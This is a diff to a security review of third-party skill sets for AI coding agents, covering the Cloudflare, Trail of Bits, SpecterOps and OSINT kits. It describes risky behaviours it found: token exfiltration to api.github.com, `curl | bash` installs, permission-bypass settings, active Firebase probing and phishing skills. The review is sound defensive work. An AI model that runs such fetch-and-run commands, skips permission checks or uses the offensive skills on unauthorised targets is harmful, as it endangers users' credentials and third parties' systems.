@@ -1,6 +1,6 @@
 # Security review of the vendored skills
 
-sandbox-ai 0.1.94 ships nine third-party skill sets (0.2.54 adds a tenth, bughunter) as **built-in kits** (`sandbox/builtin/kits/NAME`), for Claude
+sandbox-ai 0.1.94 ships nine third-party skill sets (0.2.54 adds a tenth, bughunter; 0.2.83 an eleventh, cloudflare) as **built-in kits** (`sandbox/builtin/kits/NAME`), for Claude
 Code, Codex and OpenCode alike, and one it cannot ship (claude-d3js-skill: no licence). This document is the review
 behind them: what each brings, what runs, what it may load into an agent as instructions, what talks to the
 network, what was left out and why, and how sandbox-ai keeps it in check. Reviewed 2026-11-12.
@@ -80,6 +80,10 @@ Findings are graded **risk** (needs a counter-measure, taken), **note** (worth k
 | ffuf | [jthack/ffuf_claude_skill](https://github.com/jthack/ffuf_claude_skill) (MIT per README) | `50fd4af4d8bd60cfc48fd84eda1720fbd718857d` (2025-10-16) | 5 files, 36 KiB | ok; offensive tool, authorised targets only |
 | tdd | [mattpocock/skills](https://github.com/mattpocock/skills) `skills/engineering/tdd` (MIT) | `59db609eb1e18aaf59b63284d0e52255aff0c63c` (2026-10-27) | 5 files, 8 KiB | ok; overlaps superpowers' TDD |
 | bughunter | [elementalsouls/Claude-BugHunter](https://github.com/elementalsouls/Claude-BugHunter) (MIT code, CC BY 4.0 content; v2.1.0) | `64410edb7f445e1837665e2fd713d47958a51094` (2026-11-16); 4 files from the fix commits `18670ab9dc9c171e2b198a2b7d3dadbc5e1d4af5` and `396cf485af6d26986b349d891a9190e87f4147b2` (2026-11-29) | 124 upstream files, 1.9 MiB (83 skills, 15 commands, 3 licence files, credits; the commands in three agent folders) | note: offensive skills, scope is the human's and the allow-list's; engine, cbh, scripts left out; four security-fix files; pip names listed |
+| cloudflare | [cloudflare/skills](https://github.com/cloudflare/skills) (Apache-2.0; 1.0.4) | `ff191de7d903788eceaf516a514ae7d3b56b924a` (2026-11-24) | 233 files, 757 KiB (24 skills, the LICENSE) | note: documentation maps; its scripts call api.cloudflare.com with the user's token; persist-skill.sh, MCP configs, manifests left out; every host named below |
+| trailofbits | [trailofbits/skills](https://github.com/trailofbits/skills) (CC BY-SA 4.0, share-alike) | `149d7b21f4067765b82e67029730b42d228ef4b4` (2026-11-12) | 532 files (531 in the skills, LICENSE), 3.9 MB (75 skills; 55 `.py`/`.sh` files, 0.8 MB) | note: 22 skills left out (19 need their plugin's files and subagents, 1 is macOS-only, `supply-chain-risk-auditor` reads the gh CLI's token and sends it to api.github.com without asking, `yara-rule-authoring` points at the plugin's README); `semgrep-rule-variant-creator` works by hand; one skill probes Firebase endpoints (authorised targets); tools are not installed; share-alike |
+| specterops | [SpecterOps/skills](https://github.com/SpecterOps/skills) (Apache-2.0) | `8d7ba514c342758b0c31878080be73a431d5e678` (2026-12-01) | 321 files, 8.3 MiB (60 of 81 upstream skills) | note: offensive/red-team content, authorised testing only (like bughunter); 21 skills left out - `go-review`'s, 8 `bloodhound`/`openhound` skills' (`bloodhound-analysis` too) and the 5 pretext skills' (with `phishing-campaign-builder`) real content sits outside any skill folder (plugin-level, `${CLAUDE_PLUGIN_ROOT}`/`"../../..."`), 3 `bloodhound-development` skills are installers for a private repo, `cobalt-strike-aggressor-development` (and its stub) and `cobalt-strike-malleable-c2-development` are Fortra's documentation, not redistributable; licence mix named in NOTICE; `com-proxy-triage` incomplete without binaries never vendored |
+| osint | [elementalsouls/Claude-OSINT](https://github.com/elementalsouls/Claude-OSINT) (MIT code, CC BY 4.0 content) | `c359ec1b44d01d324ba98698277e96ccbcd3e890` (2026-10-21; the newest commit of `main`) | 16 upstream files, 357 KiB (seven skills of nine: osint-autopilot with its scripts and six runbooks as `SKILL.md` only, two licence files) | note: runs active probes without asking, scope is the human's and the allow-list's; two script behaviours not fixed (nmap targets chosen by the target's DNS, spreadsheet formulas from response headers) and a prompt-injection path, named in the README; the six runbooks are text only (no installs; three of them name companions that come with bughunter; `identity-provider-recon` sends a dummy password to Okta, `continuous-exposure-monitoring` has cron recipes, `org-attack-surface` uses two paid keys, `cloud-saas-exposure` probes bucket names with `curl -sk`); descriptions over 1024 characters are shortened in the staged copy for the agents that have the limit; `osint-methodology` and `offensive-osint` left to bughunter |
 | supply-chain | **sandbox-ai's own** (not third-party; no upstream, nothing vendored) | - | 1 file, 11 KiB (SKILL.md, pinned by SHA-256 in `kit.json`) | ok; markdown only, no script, no hook, no network; off by default; tells the agent the human runs `sandbox-ai supply-chain check` |
 
 All vendored files together (without bughunter): 5.3 MiB (427 files); bughunter adds 154 files, 2.6 MiB on disk (124 upstream files, the commands in three folders), plus the two npm lockfiles of the image recipes (64 KiB).
@@ -546,6 +550,604 @@ markdown) were scanned and skimmed by heading and description; they are referenc
   `sandbox-ai mcp add burp`), `ffuf`, `nuclei`, `nmap`, `sqlmap`, `gowitness`, `whatweb`, `crtsh`, `shodan`, `gitleaks`,
   `dnstwist`, `jadx`, `frida`, `osint-mcp`, `openosint`, `maigret`: the README maps them.
 
+## cloudflare
+
+**Upstream:** cloudflare/skills (Cloudflare; plugin `cloudflare` 1.0.4), Apache-2.0 (`LICENSE`; no NOTICE file upstream).
+Pin `ff191de7d903788eceaf516a514ae7d3b56b924a`, 2026-11-24T09:10:12-08:00 ("Add Flagship and Artifacts skills"), the
+newest first-parent commit at least 14 days old when it was chosen. **Newer:** six merges (2026-12-02 to 2026-12-15): README
+install notes, Vite+ project defaults, `cf` 1.0 guidance in cf-cli, cloudflare, frameworks-on-cloudflare and wrangler, a
+new skill `programmable-flow-protection`, Oxlint advice in workers-best-practices. **Correction (fix review of 0.2.83):**
+counted in days the limit is 2026-12-02, and by hours at 2026-12-16 15:02 UTC the commit `42a677c` (2026-12-02T13:53Z, four
+added lines in `skills/cloudflare/SKILL.md`: a product-feedback paragraph that says to show the redacted report and submit only
+with explicit approval) was old enough too, as was `47dfc2c` (2026-12-02T14:39-08:00 in days); so the pin is not the
+newest eligible commit of 2026-12-16. It stays (the decision of the human: it was the newest eligible when chosen; a bump is a
+later, separate change), and `tests/test_vendored_skills.py` (`PIN_LIMIT["cloudflare"]`) now says the pinned commit's own date,
+2026-11-24, instead of suggesting that a newer one was allowed. Reviewed 2026-12-16.
+
+**What it is:** 24 skills, 232 files (229 markdown, 3 shell scripts) and the licence: agents-sdk, artifacts, basin,
+cf-cli, cloudflare, cloudflare-app-bootstrap, cloudflare-email-service, cloudflare-one, cloudflare-one-migrations,
+durable-objects, flagship, frameworks-on-cloudflare, gateway-workers, k2, nextjs-on-cloudflare,
+sandbox-migrate-to-next, sandbox-next, sandbox-stable, turnstile-spin, web-perf, workers-best-practices,
+workers-development, workers-profiling, wrangler. Almost all are maps: a table of Cloudflare documentation pages per
+task ("prefer retrieval over pre-training"), gotchas and rules for writing Workers code and configuration. Only
+`turnstile-spin` has scripts (`auth-probe.sh`, `widget-create.sh`, `validate.sh`: bash, curl, python3 -I, jq). The
+`cloudflare` skill is the hub (32 KB) with 25 reference folders (one per product: d1, kv, r2, queues, waf, tunnel, ...).
+
+**Duplicate check:** sandbox-ai's kit `security-audit` comes from another repository (cloudflare/security-audit-skill).
+cloudflare/skills has no skill of that name or purpose (its tree holds the 24 skills above and nothing about audits), so
+nothing is left out for that reason. **Name collisions:** none with the other kits' skills (the tests compare every
+vendored kit's skill names pairwise) or with sandbox-ai's own `sandbox-ai` and `sandbox-example`. The three Sandbox SDK
+skills (`sandbox-next`, `sandbox-stable`, `sandbox-migrate-to-next`) are about Cloudflare's Sandbox SDK for Workers, not
+about this sandbox; the names only look alike.
+
+**Scan and reads:** every vendored file scanned (hosts, network and process words, eval, HOME/dot paths, environment
+reads, credential words, injection and concealment phrasing, invisible and bidirectional Unicode, base64 blobs,
+binaries): no invisible character, no blob, no binary. sandbox-ai's own hidden-text checker (`sandbox/lint.py`) reports
+5 hits, all the same phrase, "never/do not ask the user to paste a secret into chat" (cloudflare-one, turnstile-spin,
+wrangler): the opposite of concealment. Read in full: the SKILL.md of turnstile-spin, cf-cli, wrangler,
+cloudflare-app-bootstrap, nextjs-on-cloudflare, web-perf, artifacts, flagship, k2, workers-profiling,
+workers-development, gateway-workers, basin, the first screens of cloudflare, cloudflare-one and sandbox-stable, all
+three scripts, `references/cli-and-mcp.md` of the email skill and every `skill-feedback.md` shape; the rest by the scan
+and a second pass for concealment phrasing, each hit read in context.
+
+**Findings:**
+
+- **note: the account API with the user's token.** turnstile-spin's scripts `curl` `https://api.cloudflare.com/client/v4`
+  (create or read a Turnstile widget, a scope probe that POSTs an invalid body and deletes a widget if one is created
+  by mistake) and `https://challenges.cloudflare.com/turnstile/v0/siteverify` (dummy token) with
+  `CLOUDFLARE_API_TOKEN`. The scripts read the token from the environment, `unset` it, give it to curl through a
+  config on stdin (not in arguments), print no secret, write nothing to disk and use `python3 -I`. The SKILL.md is
+  security-minded: no token in chat, `WRANGLER_BIN` an absolute, canonical, user-approved executable outside the
+  project (never `npx` for a credential-bearing command), a write manifest the user confirms before a widget secret is
+  fetched, a check that `.env` files are git-ignored, repository text treated as untrusted. The references of basin,
+  cloudflare-email-service and flagship show `curl` with `Authorization: Bearer $API_TOKEN` for the same API.
+  Counter-measure: none needed beyond the sandbox: `api.cloudflare.com` is blocked until the user allows it, and the
+  token only exists if the user gives it (`--secret-env`).
+- **note: it writes where the user says.** turnstile-spin offers to save the token to `~/.cf-turnstile-token`
+  (`umask 077`, the user types it) as the second way to hand it over, and to write `TURNSTILE_SECRET` into the
+  project's ignored `.env` or a Worker secret. In a sandbox `~` is the start's kept HOME; `--no-keep` or the mode
+  `paranoid` drops it. wrangler/cf-cli/durable-objects explain `wrangler secret put` (a deployment), `cf auth login`
+  (a browser sign-in; `--no-browser` prints a link and a code).
+- **note: deploy, delete and send are the user's decisions.** The skills describe `wrangler deploy`, `secret put`,
+  `cf delete --force`, `wrangler email sending send` (a real email, "use test addresses you control") and rollbacks;
+  they say to confirm account, environment and target first, to prefer `--dry-run`, to use the narrowest token scope
+  and not to allow writes to production resources without explicit intent. In a sandbox every one needs the Cloudflare
+  hosts allowed and a credential the human gave.
+- **note: it installs more skills and tools at run time.** `nextjs-on-cloudflare` tells the agent to
+  `npx skills add cloudflare/vinext` (skills of another repository, unpinned and not part of this review; "if
+  installation is unavailable, read the linked upstream SKILL.md directly"); `frameworks-on-cloudflare` points at other
+  projects' skills and docs MCP servers (TanStack Intent, Svelte, honojs/skills, Astro, Nuxt); `web-perf` shows an MCP
+  entry that runs `npx -y chrome-devtools-mcp@latest` "only when setup is within the user's authorized scope";
+  `cf-cli` and `wrangler` install `cf` (`npm install --global cf`) and `wrangler` (`npx wrangler ...`). The sandbox
+  stops all of these at the network: `registry.npmjs.org` only with `--allow-npm` (through the package guard) and
+  `github.com` only when allowed. Nothing in the kit is fetched by a start.
+- **note: steering.** The `cloudflare` hub tells the agent to "actively surface Cloudflare products that solve the
+  stated problem, even when the user has not named them" and to recommend Workers for every new site; its description
+  matches "architecture and product selection". It is vendor guidance, not a hidden instruction, and another reason the
+  kit is off by default. The 24 descriptions add about 5.4 KB to the context.
+- **note: public issue drafts.** Every skill's `references/skill-feedback.md` (24 files, the same text with the skill's name) lets the agent draft a
+  GitHub issue on cloudflare/skills when the user says the skill was wrong: it asks permission, removes secrets and
+  identifiers, shows the exact title and body, posts only after a yes (`gh issue create`) and otherwise gives a link. The
+  gates are the user's; in a sandbox `gh` and github.com are not reachable unless allowed. Kept (not edited) because
+  every SKILL.md links it.
+- **ok: no hidden instructions, no telemetry, no analytics, no update checks** in any file; no `sudo`, `rm -rf`, `curl |
+  sh` or `eval`; the only `sudo` is the line "do not use sudo without asking". No environment variable of sandbox-ai
+  is needed or set for this kit.
+
+**MCP servers named:** one, Cloudflare's remote server `https://mcp.cloudflare.com/mcp` (upstream `.mcp.json`,
+`mcp.json`, `mcp_config.json`: not vendored), which the skills use "if available": its `docs` tool in wrangler, basin and
+cloudflare-one, `search`/`execute` against the API in the email skill's cli-and-mcp.md. Without it they fetch
+developers.cloudflare.com. The others named are third parties' docs servers (Astro, Nuxt) and Chrome DevTools MCP
+(web-perf). A kit adds no MCP server: a user who wants Cloudflare's adds it with `sandbox-ai mcp` and allows
+`mcp.cloudflare.com` (HTTPS) plus the API host the server calls.
+
+**Hosts a user would allow (`--allow-host`), by skill:**
+
+| Host | Which skills | For what |
+|---|---|---|
+| `developers.cloudflare.com` | all 24 (about 1,750 links) | the documentation pages and `llms.txt` the skills tell the agent to read; without it the skills still give their rules but no live pages |
+| `api.cloudflare.com` | turnstile-spin (its scripts), basin and cloudflare-email-service (`curl` examples); every skill that has the agent run `cf` or `wrangler` against the account (cf-cli, wrangler, cloudflare-app-bootstrap, flagship, artifacts, workers-profiling, cloudflare-one) | the account API, with a token the user provides |
+| `api.sql.cloudflarestorage.com` | basin | Basin SQL queries |
+| `challenges.cloudflare.com` | turnstile-spin | Siteverify (server-side check, dummy-token validation) |
+| `dash.cloudflare.com` | cf-cli, wrangler, turnstile-spin | sign-in and the API-token page |
+| `registry.npmjs.org` (`--allow-npm`) | cf-cli, wrangler, basin, email, artifacts, flagship, agents-sdk and others | `cf`, `wrangler`, the packages the examples install |
+| `github.com` | nextjs-on-cloudflare, frameworks-on-cloudflare, web-perf, every skill-feedback.md | other projects' skills, issue drafts |
+| `web.dev`, `developer.chrome.com` | web-perf | thresholds and DevTools documentation |
+| `mcp.cloudflare.com` | (only with the user's own MCP entry) | the remote MCP server |
+
+**Left out** (`kit.json`: `left_out`, `left_out_reasons`): the plugin manifests and marketplace entries of five tools
+(`.claude-plugin`, `.codex-plugin`, `.cursor-plugin`, `.antigravity-plugin`, `plugin.json`, `.agents`); the three MCP
+configurations; the Cursor rule `rules/workers.mdc`; CI (`.github`); repository files and pictures; and from
+turnstile-spin: **`scripts/persist-skill.sh`** (it `git clone`s the upstream repository's HEAD into the project at run
+time, so unpinned and unreviewed instructions would land in the project: the kit is read-only and pinned, and SKILL.md's
+step 11, "persist the skill", has nothing to run), its `tests/` and its README (install instructions with `git clone` and
+`curl`, notes for the maintainers). SKILL.md's links to `README.md` are none; the missing script is named only in step 11.
+**Step 11 has a second branch (found by the review of 0.2.83):** after asking the human ("Save the Spin skill ...?",
+default yes, "wait for user") it runs `persist-skill.sh` for a directory-based agent, and for "a file-oriented rules target"
+it tells the agent to "install the hosted `prompt.md` directly instead": an unpinned instruction file fetched from the web.
+Nothing in the kit fetches it at a start and the host would need to be allowed, but the agent may improvise (a `git clone`
+of the repository). The kit's README says to skip step 11 and answer no: the kit is read-only and pinned.
+
+**Skill validity:** all 24 pass name = folder, `^[a-z0-9]+(-[a-z0-9]+)*$` and a description of at most 464 characters
+(limit 1024); no SKILL.md sits deeper than its skill's folder.
+
+**Offensive content:** none. The kit is for building and operating on Cloudflare; cloudflare-one covers defensive
+configuration (Access, Gateway, WARP, DLP).
+## trailofbits
+
+**Upstream:** trailofbits/skills ("Trail of Bits Skills Marketplace": 47 plugins, 99 `SKILL.md`). **Licence:** CC BY-SA 4.0
+(Attribution-ShareAlike 4.0 International): one `LICENSE` at the top, no plugin carries a licence of its own (checked: no
+other licence, notice or SPDX file in the tree). It is vendored as `LICENSE`; `NOTICE` gives the attribution (Trail of
+Bits and the authors named in the plugin manifests) and says that **share-alike applies to the kit's files** and to
+adaptations of them that are shared; sandbox-ai's own source is a separate work. `THIRD-PARTY.md` says the same. Reviewed
+2026-12-16.
+
+**Pin:** `149d7b21f4067765b82e67029730b42d228ef4b4`, 2026-11-12T12:48:47-05:00, "Add Trailmark taint-trace skill and native
+analyzer workflow (#502)" - the newest first-parent commit of `main` at least 14 days old. The only newer commit
+(`c8b8821`, 2026-12-10) adds one new plugin (`migrate-orjson-to-meteorjson`, a SKILL.md and a README); it is younger than
+14 days and touches nothing vendored.
+
+**What it is:** 75 skills (532 files, 3.9 MB: 438 markdown files, 45 Python and 10 shell files, YARA rules and
+CodeQL/Semgrep examples, ProVerif models, a 56 KB HTML template). Static analysis (semgrep, codeql, sarif-parsing,
+variant-analysis, semgrep-rule-creator, semgrep-rule-variant-creator), the Testing Handbook's fuzzing
+skills (aflpp, libfuzzer, libafl, atheris, cargo-fuzz, ruzzy, ossfuzz, address-sanitizer, coverage-analysis, harness-writing,
+...), eleven smart-contract skills (building-secure-contracts), review methods (differential-review, fp-check, sharp-edges,
+audit-context-building, spec-to-code-compliance, entry-point-analyzer, agentic-actions-auditor,
+post-patch-validation, review-walkthrough), constant-time-analysis, the 14 Trailmark skills, and engineering helpers
+(modern-python, modern-cpp, gh-cli, github-triage, open-sourcing, devcontainer-setup, goal-prompt, let-fate-decide,
+interpreting-culture-index, cvss-scoring). No skill name collides with another built-in kit or with sandbox-ai's own
+skills (checked against every `sandbox/builtin/kits/*/skills/` folder and `sandbox-ai`, `sandbox-example`); the other two
+new kits of 0.2.83 were not visible to this check.
+
+**Left out (kit.json `left_out`, with the reason of each):**
+- **19 skills that need their plugin** - their `SKILL.md` points at `../../agents/`, `../../scripts/`, `../../schemas/`,
+  `../../workflows/` or `${CLAUDE_PLUGIN_ROOT}` and at plugin subagents by name: patching-bugs, implement-patch,
+  prove-patch, reproduce-bug, validate-bug, the seven regression-hunt skills, c-review, rust-review, zeroize-audit,
+  dimensional-analysis, code-improver, pr-improver, skill-improver. A kit's `skills/NAME/` is all an agent gets, so
+  these would point at files that are not there; a vendored file is never edited. (One exception works the other way:
+  `constant-time-analysis` reads `{baseDir}/ct_analyzer/`, which upstream keeps beside the skills folder; the analyzer's
+  three Python files and its `tests/triage_samples/` (the skill points at them) are vendored in the skill's own folder,
+  unchanged, `upstream` in kit.json names the real path.)
+- **chrome-mcp-troubleshooting:** macOS-only; it moves Chrome's native-messaging files and restarts Chrome with osascript.
+- **supply-chain-risk-auditor (left out after the review of 0.2.83):** its `scripts/sources.py` `gh_token()` runs `gh auth
+  token` on every run (called from `collect.py`) and sends the result as `Authorization: Bearer` to api.github.com (urllib's
+  default opener, which follows redirects and keeps the header) without a question to the human. A sandbox's
+  `~/.config/gh/hosts.yml` can carry a canary token, and sending it ends the run; the first review graded this a note
+  ("that is what the skill is for"), which was too mild for a skill that takes a credential out of its store unasked.
+  Nothing else in the kit needs it, so it is left out (`kit.json` `left_out_reasons`), not fixed (a vendored file is never
+  edited).
+- **yara-rule-authoring (left out after the review of 0.2.83):** its SKILL.md ends with "See README.md (`../../README.md#scripts`)
+  for detailed script documentation": the plugin's README is not in the kit and a kit's `skills/NAME` cannot carry it. A
+  test now refuses any shipped file that points at a path outside its skill that the kit lacks
+  (`test_no_shipped_file_of_a_builtin_kit_points_at_a_file_the_kit_does_not_have`, with a justified allow-list); this
+  skill was the one trailofbits file it found.
+- Plugins without a skill (`git-cleanup`, `insecure-defaults`), plugin manifests and the marketplace listing, hooks
+  (fp-check, gh-cli, modern-python), `commands/`, `agents/` and `workflows/` of the plugins, `.mcp.json`, tests and evals,
+  READMEs, CI and repository tooling, the Trail of Bits logo (68 identical SVG copies) with the Codex metadata that points
+  at it (`agents/openai.yaml`; the four without an icon are kept), the scripts' tests, `pyproject.toml` and `uv.lock`
+  (development configuration; the scripts declare their dependencies inline and run with `uv run --no-project`) and two
+  Calcifier recipes.
+
+**Method:** every vendored file scanned for URLs and hosts, network APIs, process spawning, `eval`, HOME and dot-folder
+paths, environment reads, credential words, injection and concealment phrasing, invisible Unicode and base64 blobs; read in
+full: the `SKILL.md` of every skill that runs a script, drives a service or writes outside the project (second-opinion,
+gh-cli, github-triage, firebase-apk-scanner, supply-chain-risk-auditor (now left out), devcontainer-setup, open-sourcing,
+burpsuite-project-parser, review-walkthrough, taint-trace, semgrep, codeql, post-patch-validation,
+constant-time-analysis, chrome-mcp-troubleshooting), the scripts that talk to the network or start processes
+(`scanner.sh`, `sources.py`, `collect.py`'s network and credential parts, `burp-search.sh`, `run-scans.sh`,
+`render_walkthrough.py`, the taint-trace runner, `post_patch_validation.py`'s process and environment code, the
+`ct_analyzer`'s spawning) and every hit of the scan. The remaining 447 markdown files and the scripts' bodies were
+covered by the scan and a second pass for concealment phrasing, each hit read in context.
+
+- **note: no code reaches the network without a request of the agent.** Of the scripts only one makes requests:
+  `firebase-apk-scanner/scanner.sh` (curl to Google's Firebase endpoints); the other, `supply-chain-risk-auditor/scripts/sources.py`
+  (urllib to registry.npmjs.org, pypi.org, proxy.golang.org, api.deps.dev, api.osv.dev, api.scorecard.dev, api.github.com), is left out.
+  The other `urllib` hits only parse URLs. No script downloads code and runs it, no telemetry or update check anywhere;
+  `semgrep` always runs with `--metrics=off` (its SKILL says so and `run-scans.sh` enforces it), which matches the
+  sandbox's telemetry-off rule. Every request goes through the connection proxy and the allow-list.
+- **risk (not shipped): supply-chain-risk-auditor reads the `gh` login** - see the list of what is left out above. `gh-cli`
+  and `github-triage` use the `gh` CLI the same way (it reads its own login), but they run `gh` at the agent's request, as
+  any command; sandbox-ai gives `gh` no `GH_TOKEN` and does not copy the host's `gh` login into a sandbox.
+- **note (active tests of a third party's services): firebase-apk-scanner.** `scanner.sh` extracts Firebase settings from an
+  APK and then, against that project, tries to sign up an account, read and write the Realtime Database, read Firestore
+  and Storage and call Cloud Functions, deleting what it wrote (`PUT`/`POST`/`DELETE`). The skill is `disable-model-invocation`
+  and says "authorised security research only". Offensive content in an off-by-default kit for authorised testing, like ffuf
+  and bughunter; the hosts are not reachable unless the start allows them.
+- **note (data leaves through another CLI): second-opinion.** It sends a diff to Codex (`codex exec`, read-only, ephemeral)
+  or Antigravity/Gemini CLI (`agy`, `gemini`) - OpenAI's or Google's servers, with those CLIs' own logins. None is in an
+  image; the hosts must be allowed. It says never to enable automatic approval of writes.
+- **note (writes outside the project): devcontainer-setup.** Its `resources/` are templates for a project's
+  `.devcontainer/`: a Dockerfile that fetches `claude.ai/install.sh`, fnm and zsh-in-docker with `curl | bash` and adds
+  three plugin marketplaces; `devcontainer.json` forwards `CLAUDE_CODE_OAUTH_TOKEN` and `ANTHROPIC_API_KEY` from the
+  human's environment; `post_install.py` writes `~/.claude/settings.json` with `bypassPermissions` and `.zshrc` has the alias
+  `claude-yolo` (`--dangerously-skip-permissions`); `install.sh` drives the human's Docker (`devcontainer exec`, `docker
+  cp` of `~/.claude/projects`). All of it runs when the human builds the container; the SKILL tells the agent to write the
+  files, never to run them, and nothing here runs at a start. Do not run `post_install.py` in a sandbox: it would set
+  `bypassPermissions` in the kept HOME.
+- **note (runs the target's code): post-patch-validation, mutation and fuzzing skills, constant-time-analysis.**
+  `post_patch_validation.py` runs the plan's commands in scratch copies with a scrubbed environment (only named variables
+  with `--allow-env`); `ct_analyzer` compiles the file it is given with gcc, clang, go, rustc, javac, dotnet, swiftc ...;
+  the genotoxic, vector-forge, mutation-testing and fuzzing skills run the project's tests and fuzzers. That is their job
+  and happens in the sandbox, under its limits; they say the user must have authorised executing the repository's code.
+- **note (tools and packages the skills expect; nothing is installed at a start):** semgrep, codeql, uv, trailmark (PyPI,
+  Trail of Bits: `uv run` resolves `trailmark>=0.8,<0.9`, `pyyaml`, `yara-x`, `opencv-python-headless`, `numpy`,
+  `pdf2image`, `pytesseract`, `cryptography` from the scripts' inline metadata when a skill runs them), clang/LLVM,
+  AFL++, cargo-fuzz, ruzzy, slither-analyzer, tealer, zizmor, detect-secrets, ruff, ast-grep-cli, mutmut, necessist,
+  Burp Suite Professional, apktool, jq, gh, poppler/tesseract, Mull, Joern, Psalm, codex, agy and gemini. Their
+  installation lines (`curl | sh` for uv and prek, `curl | sudo bash` for Mull's apt repository, `uv tool install`,
+  `cargo install`, `gem install`, `npm i -g`) are documentation in the references; in a sandbox they go through the package
+  guard, the registries are reachable only with the matching allow, and `sudo` does not exist.
+- **note: `semgrep-rule-variant-creator` works by hand.** Its main route is a plugin workflow
+  (`/semgrep-rule-variant-creator:port-rule-to-languages`, the script `workflows/port-rule-to-languages.js` at the plugin root,
+  `${CLAUDE_PLUGIN_ROOT}`/`${CODEX_PLUGIN_ROOT}`); none of that is vendored. Its phases 1-4 are written to be done by hand
+  and it names a third route ("resolve `{baseDir}/references` from the directory containing this loaded SKILL.md"), so the
+  skill works, without its workflow. It is the one `${CLAUDE_PLUGIN_ROOT}` the new reference test allows (the allow-list
+  gives the reason).
+- **note: `{baseDir}`.** About a dozen skills and references (agentic-actions-auditor, fp-check, sarif-parsing, the
+  semgrep-rule skills ...) write `{baseDir}` for the skill's folder; only Claude Code substitutes it. For other agents it
+  means the skill's own folder; the kit's README says so.
+- **note: the optional plugin helpers are absent.** Skills that mention a slash command, a JavaScript workflow or a plugin
+  subagent beside a manual procedure (audit-context-building, spec-to-code-compliance, differential-review, fp-check,
+  codeql, variant-analysis, taint-trace, trailmark's slicing and review skills) work by hand or with the host's own
+  subagents; the ones that cannot are the 19 left out (the two left out in the review of 0.2.83, above, are named for their own reasons).
+- **ok: hidden Unicode.** Three files: a zero width joiner inside a family emoji (`sharp-edges/references/lang-swift.md`) and
+  a zero width space before a code fence that must not close the example it sits in (the two `ANALYSIS_FORMAT.md`); the
+  privacy check warns about them (warn, not block).
+- **ok: no injection or concealment.** The scan's 268 phrase hits are descriptions of attacks (the agentic-actions-auditor,
+  sharp-edges and YARA references), "silently" in rules against silent failure, and the semgrep telemetry rule. Nothing tells
+  the agent to hide an action from the user, to ignore instructions, to send data out, or to turn a guard off (second-opinion
+  and the devcontainer's `.zshrc` mention `--dangerously-skip-permissions`: the first forbids it, the second is the human's
+  container). No base64 blob. 139 files name URLs, almost all documentation links; the run-time ones are listed above.
+- **note: placeholder keys.** `firebase-apk-scanner/references/vulnerabilities.md` writes the Google API key shape with
+  placeholders and one invented example: the push privacy check blocks that shape, so `sandbox/privacy.py` allows exactly
+  those whole lines of that one file (`tests/test_trailofbits_privacy.py`; a real-looking key in the file stays blocked).
+- **note: off by default, size.** Seventy-five descriptions (about 410 characters each on average, the longest about 900) would be in every
+  session's context if the kit is on; the kit is for a security-research session, not for every start.
+## specterops
+
+**Upstream:** [SpecterOps/skills](https://github.com/SpecterOps/skills), top-level Apache-2.0. Pin
+`8d7ba514c342758b0c31878080be73a431d5e678`, committed 2026-12-01 (the newest first-parent commit of `main` at least
+14 days before this release).
+
+**What it is:** 81 skills across 26 Claude/Codex plugins plus 3 standalone `skills/` entries - Windows/macOS/Linux
+tradecraft, Cobalt Strike/Mythic/Outflank C2 development, Beacon Object File and Electron payload work, offensive
+infrastructure (SSH, proxychains, nftables, IaC attack surface), OSINT and social-engineering pretexts, report
+drafting and engagement timelines, reverse engineering (Binary Ninja/Ghidra MCP), SCCM takeover validation, and
+CWE/OWASP/OpenSSF/Go/C++/web-app code review. 60 of the 81 ship (70 until the review of 0.2.83 found that ten point at
+files the kit does not have, or are documentation that may not be redistributed); each kept skill's own folder (`SKILL.md`,
+`references/`, `assets/`, `agents/openai.yaml`) is unchanged and, for the `mythic-*` trio's `../sibling-skill/references/...`
+links, self-contained within the flat `skills/` folder. Like `bughunter`, this is red-team/security-research
+content: off by default, for authorised testing and assessment work.
+
+**Left out (21 of 81 skills, with why; the last bullets are the review of 0.2.83):**
+
+- **`go-review`** - its skill folder holds only `SKILL.md`; the orchestrator, worker/judge protocols, and scripts it
+  runs all sit at the plugin level (`plugins/go-review/{scripts,prompts,agents,references}/`), reached through
+  `${CLAUDE_PLUGIN_ROOT}`/`${CODEX_PLUGIN_ROOT}`/`${GO_REVIEW_PLUGIN_ROOT}` and `"../../scripts/..."` - a real
+  plugin install's layout, not sandbox-ai's flat per-kit `skills/` folder. Fixing the paths would mean editing the
+  vendored `SKILL.md`, which is not done.
+- **`azurehound-analysis`, `bloodhound-ad-analysis`, `bloodhound-opengraph`, `bloodhound-query`,
+  `openhound-github`, `openhound-jamf`, `openhound-okta`** (7 of the `bloodhound` plugin's 9 skills) - the same
+  problem one level worse: each has no `references/` of its own at all, and its entire workflow is "read
+  `../../references/docs/...`", "search `../../references/query-indexes/...`" into
+  `plugins/bloodhound/references/` (methodology docs, query-indexes, and 357+18 files of vendored query snapshots
+  and examples with their own MIT/Apache-2.0 notices) two levels above the skill - a plugin-level folder a flat kit
+  cannot place. Left out entirely, with that folder. **`openhound-development`** ships: it carries its own `references/`
+  and keeps working. (`bloodhound-analysis`, first kept as "self-contained", is left out too, see below.)
+- **`bhe-dev-bootstrap`, `bhe-sample-data-ingest`, `bhe-ui-playwright`** (the `bloodhound-development` plugin) -
+  installers/dev-bootstrap for SpecterOps's own private `bloodhound-enterprise` checkout and private `bloodhound`
+  plugin, not available to sandbox-ai's users: `bhe-dev-bootstrap`'s scripts bring up a Docker Compose stack and set
+  a default `admin`/`admin` login, `bhe-sample-data-ingest` downloads BloodHound's sample dataset and POSTs to a BHE
+  API, `bhe-ui-playwright` installs Playwright and a browser - run-time fetches/installs no vendored kit does.
+
+- **`bloodhound-analysis`** (left out in the review of 0.2.83: the earlier claim that it is self-contained was wrong) - its
+  SKILL.md lines 60-62 and 79 send the agent to `../../references/docs/*.md`, `../../references/query-indexes/` and
+  `../../references/examples/` (plugin-level, not in the kit) and lines 80-83 to seven skills that are left out
+  (`$bloodhound-query`, `$bloodhound-ad-analysis`, `$azurehound-analysis`, `$openhound-github`, `$openhound-jamf`,
+  `$openhound-okta`, `$bloodhound-opengraph`); step 4 of its workflow ("Load references before writing attack queries") is
+  unusable. The same reason as the seven, applied the same way.
+- **`phishing-pretext`, `vishing-pretext`, `pretext-brainstormer`, `credential-harvest-landing-page-copy`,
+  `phishing-email-html`** (the `social-engineering` plugin; review of 0.2.83) - each says "Read
+  `../../references/persuasion-principles.md`" (line 12 or 13): a plugin-level file
+  (`plugins/social-engineering/references/persuasion-principles.md`) that is not in the kit and that a flat `skills/` folder
+  cannot place. **`phishing-campaign-builder`** only runs those five in order and is left out with them.
